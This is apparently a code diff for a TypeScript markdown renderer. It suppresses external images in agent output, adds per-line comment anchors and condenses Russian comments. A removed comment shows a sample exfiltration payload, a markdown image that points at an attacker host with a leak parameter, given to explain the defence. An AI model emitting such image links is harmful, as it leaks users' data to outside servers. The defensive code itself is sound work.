@@ -1,11 +1,9 @@
 import MarkdownIt from 'markdown-it'
 import Token from 'markdown-it/lib/token.mjs'
 
-// Единственный экземпляр markdown-it на модуль (конфигурация дословно из app.js).
 const md = new MarkdownIt({ html: false, linkify: true })
 
-// Внешние ссылки открываются в новой вкладке (decorateLinks в app.js) — через
-// переопределение рендерера, чтобы работало с dangerouslySetInnerHTML без DOM-доступа.
+// Через renderer, чтобы работало с dangerouslySetInnerHTML без доступа к DOM.
 const renderLinkOpen =
   md.renderer.rules.link_open ??
   ((tokens, idx, options, _env, self) => self.renderToken(tokens, idx, options))
@@ -24,17 +22,14 @@ md.renderer.rules.link_open = (tokens, idx, options, env, self) => {
   return renderLinkOpen(tokens, idx, options, env, self)
 }
 
-// Глушение внешних markdown-картинок. `![](https://attacker/?leak)` — существующий канал эксфильтрации из
-// текста агента: браузер тянет внешний URL при рендере.
+// Внешняя картинка из текста агента это канал эксфильтрации: браузер тянет URL при рендере.
 const renderImage =
   md.renderer.rules.image ??
   ((tokens, idx, options, _env, self) => self.renderToken(tokens, idx, options))
 
-// isSameOriginImageSrc — true для относительных/абсолютно-путевых ссылок того же
-// origin; false для protocol-relative (`//host`) и любой явной схемы (`scheme:`).
+// false для protocol-relative и любой явной схемы.
 export function isSameOriginImageSrc(src: string): boolean {
   if (src === '' || src.startsWith('//')) return false
-  // Явная схема вида `http:`, `data:`, `javascript:` — RFC3986 scheme-префикс.
   if (/^[a-zA-Z][a-zA-Z0-9+.-]*:/.test(src)) return false
   return true
 }
@@ -59,8 +54,7 @@ const SPECIAL_SECTIONS: Record<string, SpecialSection> = {
   '## Acceptance Criteria': { css: 'plan-section-criteria', icon: '✓', label: 'Acceptance Criteria' },
 }
 
-// codeBlockLineRanges берёт 0-based [start,end) из markdown-it, чтобы маркеры картинок внутри любого
-// code-блока оставались текстом.
+// 0-based [start,end); маркеры картинок внутри code-блока остаются текстом.
 export function codeBlockLineRanges(text: string): Array<[number, number]> {
   const ranges: Array<[number, number]> = []
   for (const token of md.parse(text, {})) {
@@ -71,16 +65,12 @@ export function codeBlockLineRanges(text: string): Array<[number, number]> {
   return ranges
 }
 
-// Блочный рендер markdown: спецсекции (## Assumptions / ## Acceptance Criteria) в сворачиваемых обёртках +
-// чекбоксы. Соответствует renderMarkdownHTML + decorate в текущем app.js.
 export function renderMarkdown(text: string): string {
   if (text.trim() === '') return ''
 
   return decorateCheckboxes(splitAndRender(text))
 }
 
-// Нейтральный блочный рендер markdown БЕЗ plan-специфики: не сворачивает спец-секции и НЕ применяет
-// decorateCheckboxes.
 export function renderPlainMarkdown(text: string): string {
   if (text.trim() === '') return ''
   return md.render(text)
@@ -88,8 +78,7 @@ export function renderPlainMarkdown(text: string): string {
 
 type MarkdownCacheLimits = { maxEntries: number; maxChars: number }
 
-// LRU поверх Map (порядок вставки = порядок свежести): лимит и по числу записей, и по сумме длин входа,
-// чтобы кэш не рос вместе с раном.
+// LRU: порядок вставки Map это свежесть; лимит по числу записей и сумме длин входа.
 export function createMarkdownCache<T = string>(render: (text: string) => T, limits: MarkdownCacheLimits): (text: string) => T {
   const entries = new Map<string, T>()
   let totalChars = 0
@@ -113,7 +102,6 @@ export function createMarkdownCache<T = string>(render: (text: string) => T, lim
   }
 }
 
-// Строки ленты не меняются между рендерами: неизменённый текст не разбирается заново.
 const FEED_CACHE_LIMITS = { maxEntries: 500, maxChars: 2_000_000 }
 export const renderPlainMarkdownCached = createMarkdownCache(renderPlainMarkdown, FEED_CACHE_LIMITS)
 export const renderMarkdownCached = createMarkdownCache(renderMarkdown, FEED_CACHE_LIMITS)
@@ -191,12 +179,10 @@ function decorateCheckboxes(html: string): string {
     .replace(/\[ \]/g, '<span class="cb cb-open">&#9744;</span>')
 }
 
-// Отдельный markdown-it для data-line якорей изолирует правила fence/checkbox от остальных рендеров;
-// html:false.
+// Отдельный экземпляр: правила fence и чекбоксов не влияют на остальные рендеры.
 const anchoredMd = new MarkdownIt({ html: false, linkify: true })
 
-// Те же правила безопасности, что у общего `md`: внешние ссылки target=_blank/rel, глушение внешних
-// (не-same-origin) картинок. Дублируем на anchoredMd, а не мутируем общий экземпляр.
+// Те же правила безопасности, что у общего `md`: target/rel у внешних ссылок, без внешних картинок.
 const anchoredLinkOpen =
   anchoredMd.renderer.rules.link_open ??
   ((tokens, idx, options, _env, self) => self.renderToken(tokens, idx, options))
@@ -226,8 +212,7 @@ anchoredMd.renderer.rules.image = (tokens, idx, options, env, self) => {
   return anchoredImage(tokens, idx, options, env, self)
 }
 
-// Token-aware чекбоксы: подменяем ТОЛЬКО правило `text` — вызываем сохранённый дефолтный рендерер, затем
-// заменяем литеральные `[x]`/`[ ]` в его БЕЗОПАСНОМ результате.
+// Замена `[x]`/`[ ]` идёт в уже безопасном результате штатного рендерера.
 const anchoredText =
   anchoredMd.renderer.rules.text ??
   ((tokens, idx) => escapeHtml(tokens[idx]?.content ?? ''))
@@ -240,8 +225,7 @@ anchoredMd.renderer.rules.text = (tokens, idx, options, env, self) => {
 
 type AnchoredToken = ReturnType<typeof anchoredMd.parse>[number]
 
-// Строки кода — отдельные якоря внутри <pre>, поэтому комментарий ставится на конкретную строку, а не на
-// весь блок. Экранирование остаётся за штатным рендерером: он отдаёт <code>…</code> с уже безопасным телом.
+// Каждая строка кода получает свой якорь для комментария. escapedBody уже экранирован штатным рендерером.
 function wrapCodeLines(escapedBody: string, codeLines: Array<number | null>): string {
   if (codeLines.length === 0) return ''
   const lines = escapedBody.split('\n')
@@ -256,15 +240,12 @@ function wrapCodeLines(escapedBody: string, codeLines: Array<number | null>): st
     .join('')
 }
 
-// Строка-маркер fence (```lang / ```) показывается внутри <pre> такой же строкой, как код: у неё свой номер и
-// своё выравнивание, а не отдельный блок снаружи рамки.
 function fenceMarkerRow(line: number, sourceLines: string[]): string {
   const source = escapeHtml((sourceLines[line - 1] ?? '').trim())
   return `<span class="md-code-line md-fence-line" ${anchorAttrString(line)}>${source}</span>`
 }
 
-// fence/code_block wrapper-rule: номера строк лежат в token.meta. Никогда не конкатенируем
-// token.info/token.content напрямую (XSS).
+// token.info и token.content напрямую не конкатенировать: XSS.
 function wrapFenceRule(defaultRule: NonNullable<typeof anchoredMd.renderer.rules.fence>) {
   return (
     tokens: Parameters<typeof defaultRule>[0],
@@ -310,22 +291,20 @@ anchoredMd.renderer.rules.thead_close = (tokens, idx, options, env, self) => {
   return rule + defaultTheadClose(tokens, idx, options, env, self)
 }
 
-// Один top-level markdown-блок, отрендеренный ЦЕЛИКОМ. gap — строка вне блоков (пустая, определение ссылки):
-// без собственных margin, её высота — только сама строка-заглушка.
+// gap: строка вне блоков (пустая, определение ссылки).
 export type Block = { startLine: number; endLineExclusive: number; html: string; gap?: true }
 
-// Секция: 'plain' — обычные блоки; 'special' — спец-секция плана, у которой ЗАГОЛОВОК вырезан.
+// 'special': спец-секция плана с вырезанным заголовком.
 export type Section = { kind: 'plain' | 'special'; special?: SpecialSection; blocks: Block[] }
 
-// env парса/рендера: исходные строки нужны правилу fence, чтобы показать строки-маркеры ```.
+// Исходные строки нужны правилу fence, чтобы показать строки-маркеры ```.
 type AnchoredEnv = { sourceLines: string[] }
 
-// Строки, которые у fence/code_block подписываются номерами (1-based; null — строка уже занята другим якорем).
+// 1-based; null: строка занята другим якорем.
 type CodeMeta = { dataLine?: number; codeLines: Array<number | null>; closeLine?: number }
 type TableRuleMeta = { ruleLine: number; columns: number }
 
-// Атрибуты якоря, попадающие в innerHTML. Значения безопасны (только числовой номер строки), но React ими
-// НЕ владеет — их навешивает/снимает императивный слой (Part B).
+// React этими атрибутами не владеет: их навешивает и снимает императивный слой.
 function anchorAttrPairs(line: number): Array<[string, string]> {
   return [
     ['data-line', String(line)],
@@ -341,8 +320,7 @@ function anchorAttrString(line: number): string {
     .join(' ')
 }
 
-// Строка, у которой нет собственного отрисованного элемента (пустая, разделитель, закрывающий fence): показываем
-// исходный текст; номер рисует CSS из data-line, как у остальных строк. <span>, а не <div>: строка может оказаться внутри <p>/<h1>.
+// <span>, а не <div>: строка может оказаться внутри <p>/<h1>.
 function lineRowHtml(line: number, source: string): string {
   const blank = source.trim() === ''
   return (
@@ -351,7 +329,6 @@ function lineRowHtml(line: number, source: string): string {
   )
 }
 
-// Строка, чей исходный текст уже показан внутри абзаца: пустая строка-якорь, номер рисует CSS.
 function numberOnlyRowHtml(line: number): string {
   return `<span class="md-line-row" ${anchorAttrString(line)}></span>`
 }
@@ -373,17 +350,16 @@ function isAnchorCandidate(token: AnchoredToken): boolean {
   return false
 }
 
-// Якорь начала блока: вложенные кандидаты на ДРУГИХ строках (loose-list 2-й абзац, абзац blockquote, вложенный
-// li) — самостоятельные якоря. Занятые строки записываются в covered (0-based).
+// Вложенные кандидаты на других строках это самостоятельные якоря; занятые пишутся в covered (0-based).
 function annotateBlockStarts(tokens: AnchoredToken[], covered: Set<number>): void {
-  const bestByLine = new Map<number, number>() // startLine(0-based) -> chosen token index
+  const bestByLine = new Map<number, number>()
 
   for (let i = 0; i < tokens.length; i++) {
     const token = tokens[i]
     if (token === undefined || !isAnchorCandidate(token)) continue
     const line = (token.map as [number, number])[0]
     const current = bestByLine.get(line)
-    // Строгое `<` сохраняет первый токен при равном level (ничья — по порядку).
+    // Строгое `<`: при равном level остаётся первый.
     if (current === undefined || token.level < tokens[current]!.level) {
       bestByLine.set(line, i)
     }
@@ -406,7 +382,6 @@ function contentLineCount(content: string): number {
   return content.split('\n').length - (content.endsWith('\n') ? 1 : 0)
 }
 
-// Каждая строка кода и закрывающая строка fence получают свой якорь.
 function annotateCodeLines(tokens: AnchoredToken[], covered: Set<number>): void {
   for (const token of tokens) {
     if ((token.type !== 'fence' && token.type !== 'code_block') || token.map === null) continue
@@ -425,7 +400,7 @@ function annotateCodeLines(tokens: AnchoredToken[], covered: Set<number>): void 
   }
 }
 
-// У <td> нет доступа к data-line родителя <tr>: номер строки дублируется на первой ячейке — для плашки в CSS.
+// <td> не видит data-line у <tr>, поэтому номер дублируется на первой ячейке для CSS.
 function annotateTableRowPlates(tokens: AnchoredToken[]): void {
   let rowLine: string | null = null
   for (const token of tokens) {
@@ -438,7 +413,6 @@ function annotateTableRowPlates(tokens: AnchoredToken[]): void {
   }
 }
 
-// Разделитель таблицы идёт сразу за строкой заголовка.
 function annotateTableRules(tokens: AnchoredToken[], covered: Set<number>): void {
   let headStart: number | null = null
   let columns = 0
@@ -466,9 +440,7 @@ const isLineBreak = (token: AnchoredToken): boolean => token.type === 'softbreak
 
 const FIRST_LINE_OPEN = '<span class="md-first-line">'
 
-// У пункта списка или абзаца цитаты, чьё содержимое — не последний блок (вложенный список, второй абзац,
-// строка-заглушка после пункта), значок комментария нельзя поставить в конец элемента: первая строка
-// получает собственную обёртку.
+// Тогда значок комментария не поставить в конец элемента: первая строка получает свою обёртку.
 function hasBlocksAfterText(tokens: AnchoredToken[], index: number): boolean {
   const opener = tokens[index - 2]
   const paragraph = tokens[index - 1]
@@ -479,9 +451,7 @@ function hasBlocksAfterText(tokens: AnchoredToken[], index: number): boolean {
   return (opener.map?.[1] ?? 0) > (paragraph.map?.[1] ?? 0)
 }
 
-// Каждая строка абзаца — свой блок (md-first-line, md-cont-line); форматирование через перенос закрывается и
-// открывается заново. Если переносов меньше строк (многострочный code-span), текст не трогаем: строки получают
-// пустые якоря с номером.
+// Если переносов меньше строк (многострочный code-span), текст не трогаем: пустые якоря с номером.
 function annotateContinuationLines(tokens: AnchoredToken[], covered: Set<number>): void {
   tokens.forEach((token, index) => {
     if (token.type !== 'inline' || token.map === null || token.children === null) return
@@ -513,7 +483,7 @@ function annotateContinuationLines(tokens: AnchoredToken[], covered: Set<number>
       }
       for (const open of [...openTags].reverse()) children.push(htmlInline(`</${open.tag}>`))
       children.push(htmlInline('</span>'))
-      // Строки — блоки, поэтому <br> между ними дал бы лишнюю пустую строку.
+      // Строки уже блоки: <br> дал бы лишнюю пустую строку.
       children.push(child.type === 'hardbreak' ? htmlInline('\n') : child)
       line++
       covered.add(line)
@@ -524,7 +494,6 @@ function annotateContinuationLines(tokens: AnchoredToken[], covered: Set<number>
   })
 }
 
-// Строка-заглушка в потоке токенов: html_block рендерится как есть.
 function rowToken(line: number, level: number, sourceLines: string[]): AnchoredToken {
   const token = new Token('html_block', '', 0)
   token.content = lineRowHtml(line + 1, sourceLines[line] ?? '')
@@ -534,8 +503,7 @@ function rowToken(line: number, level: number, sourceLines: string[]): AnchoredT
   return token
 }
 
-// Строки без якоря (пустые, определения ссылок, подчёркивание setext) вставляются как строки-заглушки в самый
-// внутренний контейнер, куда они попадают по номеру; вне блоков получаются отдельные top-level блоки.
+// Пустые, определения ссылок и подчёркивание setext идут заглушками в самый внутренний контейнер.
 function insertUncoveredRows(tokens: AnchoredToken[], covered: Set<number>, sourceLines: string[], lineCount: number): AnchoredToken[] {
   const pending: number[] = []
   for (let line = 0; line < lineCount; line++) if (!covered.has(line)) pending.push(line)
@@ -566,8 +534,7 @@ function insertUncoveredRows(tokens: AnchoredToken[], covered: Set<number>, sour
   return out
 }
 
-// Сегментация на top-level блоки: от open-токена уровня 0 до matching close уровня 0. Блок НЕ рвём —
-// удаление одного heading_open оставило бы висячие inline+heading_close.
+// Блок не рвём: без heading_open остались бы висячие inline и heading_close.
 type TopBlockRange = { open: number; closeExclusive: number; map: [number, number] }
 
 function topBlockRanges(tokens: ReturnType<typeof anchoredMd.parse>): TopBlockRange[] {
@@ -580,7 +547,6 @@ function topBlockRanges(tokens: ReturnType<typeof anchoredMd.parse>): TopBlockRa
       continue
     }
     if (token.nesting === 1) {
-      // Найти matching close уровня 0.
       let j = i + 1
       while (j < tokens.length && !(tokens[j]!.level === 0 && tokens[j]!.nesting === -1)) j++
       if (token.map !== null) ranges.push({ open: i, closeExclusive: j + 1, map: token.map })
@@ -595,8 +561,7 @@ function topBlockRanges(tokens: ReturnType<typeof anchoredMd.parse>): TopBlockRa
   return ranges
 }
 
-// renderAnchoredSections — главный anchored-рендер. ОДИН парс полного текста → token.map ГЛОБАЛЬНЫЕ.
-// Каждая исходная строка 1..N получает ровно один элемент с data-line.
+// Один парс всего текста, чтобы token.map были глобальными: у каждой строки ровно один data-line.
 export function renderAnchoredSections(
   text: string,
   opts: { specialSections: boolean },
@@ -604,7 +569,6 @@ export function renderAnchoredSections(
   if (text.trim() === '') return []
 
   const lines = text.split('\n')
-  // Хвостовой перевод строки не открывает ещё одну строку.
   const lineCount = text.endsWith('\n') ? lines.length - 1 : lines.length
   const env: AnchoredEnv = { sourceLines: lines }
   const parsed = anchoredMd.parse(text, env)
@@ -630,18 +594,15 @@ export function renderAnchoredSections(
 
   const ranges = topBlockRanges(tokens)
 
-  // DialogChannel: плоские блоки, спец-секции не трогаем.
   if (!opts.specialSections) {
     return [{ kind: 'plain', blocks: ranges.map(renderBlockRange) }]
   }
 
-  // PlanPanel: группировка по спец-секциям.
   const sections: Section[] = []
   let current: Section = { kind: 'plain', blocks: [] }
 
   const pushCurrent = () => {
-    // Пустые 'plain'-секции отбрасываем; 'special' сохраняем даже без блоков
-    // (заголовок/обёртка должны отрисоваться).
+    // 'special' сохраняем и без блоков: заголовок и обёртка должны отрисоваться.
     if (current.kind === 'special' || current.blocks.length > 0) sections.push(current)
   }
 
@@ -649,8 +610,7 @@ export function renderAnchoredSections(
     const rawLine = lines[range.map[0]] ?? ''
     const special = isSpecialSection(rawLine)
     if (special !== null) {
-      // Открываем новую спец-секцию, ВЫРЕЗАЯ её heading-блок (open+inline+close); строка заголовка остаётся
-      // доступной для комментария как строка-заглушка.
+      // Heading спец-секции вырезается; его строка остаётся комментируемой заглушкой.
       pushCurrent()
       current = { kind: 'special', special, blocks: [] }
       for (let line = range.map[0]; line < range.map[1]; line++) {
@@ -664,8 +624,7 @@ export function renderAnchoredSections(
       }
       continue
     }
-    // Закрытие спец-секции — следующий top-level H2 (в т.ч. обычный ## Other),
-    // который затем рендерится нормально в новой 'plain'-секции.
+    // Спец-секцию закрывает следующий H2 любого вида.
     if (current.kind === 'special' && isHeading2(rawLine)) {
       pushCurrent()
       current = { kind: 'plain', blocks: [] }
